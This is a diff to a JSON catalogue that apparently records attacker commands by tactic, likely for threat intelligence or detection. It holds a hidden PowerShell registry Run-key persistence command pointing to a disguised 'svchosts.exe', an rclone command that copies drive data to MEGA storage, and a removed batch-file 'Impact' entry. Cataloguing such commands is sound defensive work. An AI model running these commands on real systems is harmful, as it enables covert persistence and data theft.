@@ -42,7 +42,7 @@
   {
    "kind": "command",
    "platform": "windows",
-   "raw": "powershell -WindowStyle hidden -Command \"if (-Not (Test-Path 'HKCU:\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\App')) { Set-ItemProperty -Path 'HKCU:\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run' -Name 'App' -Value '%PUBLIC%\\\\Music\\\\svchosts.exe' }\"",
+   "raw": "powershell -WindowStyle hidden -Command \"if (-Not (Test-Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\App')) { Set-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' -Name 'App' -Value '%PUBLIC%\\\\Music\\svchosts.exe' }\"",
    "program": "powershell.exe",
    "section": "Persistence"
   },
@@ -72,13 +72,6 @@
    "raw": "%WINDIR%\\system32\\cmd.exe /C .\\rclone.exe copy \"E:\\REDACTED\\domain\" mega:REDACTED/domain -q --ignore-existing --REDACTED-confirm --multi-thread-streams 12 --transfers 12 --no-console",
    "program": "cmd.exe",
    "section": "Exfiltration"
-  },
-  {
-   "kind": "command",
-   "platform": "windows",
-   "raw": "\"%WINDIR%\\System32\\cmd.exe\" /C \"%PUBLIC%\\Music\\SETUP.bat\"",
-   "program": "cmd.exe",
-   "section": "Impact"
   },
   {
    "kind": "command",
